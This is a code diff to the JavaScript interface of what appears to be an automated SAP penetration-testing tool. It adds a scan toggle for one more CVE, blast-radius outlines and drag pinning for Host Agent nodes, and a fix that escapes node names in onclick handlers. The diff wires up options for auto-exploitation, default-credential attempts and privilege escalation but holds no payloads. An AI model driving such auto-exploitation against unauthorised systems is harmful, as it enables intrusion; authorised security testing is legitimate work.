@@ -19939,6 +20828,7 @@ async function launchAutoPwn() {
     scan_gw:     document.getElementById('apwn-scan-gw').checked,
     scan_10kblaze: document.getElementById('apwn-scan-10k').checked,
     scan_cve_31324: document.getElementById('apwn-scan-31324').checked,
+    scan_cve_42884: document.getElementById('apwn-scan-42884').checked,
     scan_recon:  document.getElementById('apwn-scan-recon').checked,
     try_dpmon_sap_star: document.getElementById('apwn-dpmon-sapstar').checked,
     include_lpe: document.getElementById('apwn-lpe').checked,
@@ -21304,6 +22194,19 @@ function _reapplyBlast() {
     const meta = nodes[sid];
     if (meta) _attachBlastOutline(el, _blastRingColor(meta.hop), false);
   });
+  // Host Agent boxes carry data-hostctl (not data-sid); their trust-graph id
+  // is the "HOSTCTL:<host>" sentinel (#91).  Outline them too so a flood
+  // anchored on a Host Agent shows its own dashed ring, and a Host Agent that
+  // lands in another node's reachable set / exposure cone is lit by hop.
+  document.querySelectorAll('g.node-box[data-hostctl]').forEach(function(el) {
+    const sid = 'HOSTCTL:' + el.getAttribute('data-hostctl');
+    if (sid === _blastState.anchor) {
+      _attachBlastOutline(el, '#ffffff', true);
+      return;
+    }
+    const meta = nodes[sid];
+    if (meta) _attachBlastOutline(el, _blastRingColor(meta.hop), false);
+  });
 }
 
 function _attachBlastOutline(el, color, isAnchor) {
@@ -21634,6 +22537,9 @@ function resetLayout() {
   Object.values(mapState.nodes || {}).forEach(n => { n._x = null; n._y = null; });
   Object.values(mapState.scc_nodes || {}).forEach(sn => { sn._x = null; sn._y = null; });
   Object.values(mapState.btp_subaccounts || {}).forEach(bn => { bn._x = null; bn._y = null; });
+  // Host Agents re-flow beside their host every render; drop any drag pin
+  // so a reset returns them to the auto position too.
+  Object.values(mapState.host_control_nodes || {}).forEach(hn => { hn._x = null; hn._y = null; hn._userPlaced = false; });
   // Lay out into an actual GRID (what the menu label promises) rather
   // than leaving it to updateMap()'s IP-zone stacking, which collapses
   // to a single tall column when systems share a host — that produced
@@ -22621,13 +23527,13 @@ function renderFindings() {
     const sev = _SEV_LABEL[f.severity] || 'INFO';
     const node = _escapeHtml(f.node || '?');
     const nodeClick = f.node
-      ? ` onclick="focusFindingNode('${_escapeHtml(f.node)}')"`
+      ? ` onclick="focusFindingNode('${escJsq(f.node)}')"`
       : '';
     const cve = f.cve
       ? ` <span class="finding-cve">${_escapeHtml(f.cve)}</span>` : '';
     const nextStep = _findingNextStep(f);
     const nextHtml = nextStep
-      ? ` <span class="finding-action" onclick="selectedNodeSid='${_escapeHtml(f.node)}';ctxAction('${nextStep.action}')">${nextStep.label} →</span>`
+      ? ` <span class="finding-action" onclick="selectedNodeSid='${escJsq(f.node)}';ctxAction('${nextStep.action}')">${nextStep.label} →</span>`
       : '';
     return `<div class="finding-row sev-${sev}">`
       + `<span class="finding-sev">${sev}</span>`
@@ -22680,7 +23586,7 @@ function renderFindings() {
       const ss = String(ts.getSeconds()).padStart(2, '0');
       const dismissed = _dismissedFindingIds.has(f.id);
       const nodeClick = f.node
-        ? ` onclick="focusFindingNode('${_escapeHtml(f.node)}')"`
+        ? ` onclick="focusFindingNode('${escJsq(f.node)}')"`
         : '';
       rows.push(
         `<div class="finding-log-row sev-${sev}"`
@@ -22888,7 +23794,12 @@ document.addEventListener('mousemove', e => {
     pt.x = e.clientX; pt.y = e.clientY;
     const svgPt = pt.matrixTransform(svg.getScreenCTM().inverse());
     const dt = _getDragTarget(dragNode);
-    if (dt) { dt._x = svgPt.x - dragOffset.x; dt._y = svgPt.y - dragOffset.y; }
+    if (dt) {
+      dt._x = svgPt.x - dragOffset.x; dt._y = svgPt.y - dragOffset.y;
+      // Pin a Host Agent the instant it is dragged so the per-render
+      // re-flow stops moving it out from under the cursor.
+      if (dragMoved && dragNode.startsWith('hostctl:')) dt._userPlaced = true;
+    }
     updateMap();
   } else if (isPanning) {
     viewBoxUserControlled = true;
@@ -23105,6 +24016,7 @@ document.getElementById('map-ctx-menu').addEventListener('click', function(e) {
     case 'map_check_all_gw': checkAllGateways(); break;
     case 'map_check_all_betrusted': checkAllBetrusted(); break;
     case 'map_check_all_cve_31324': checkAllCve31324(); break;
+    case 'map_check_all_cve_42884': checkAllCve42884(); break;
     case 'map_check_all_cve_6287': checkAllCve6287(); break;
     case 'map_check_all_cve_22536': checkAllCve22536(); break;
     case 'map_check_all_cve_58240': checkAllCve58240(); break;
@@ -23112,6 +24024,7 @@ document.getElementById('map-ctx-menu').addEventListener('click', function(e) {
     case 'map_check_all_snc': checkAllSnc(); break;
     case 'map_attack_coverage': showAttackCoverage(); break;
     case 'map_analyze_chains': analyzeChains(); break;
+    case 'map_lock_whitelist': showLockWhitelistModal(); break;
     case 'map_fit': fitMap(); break;
     case 'map_reset_layout': resetLayout(); break;
   }
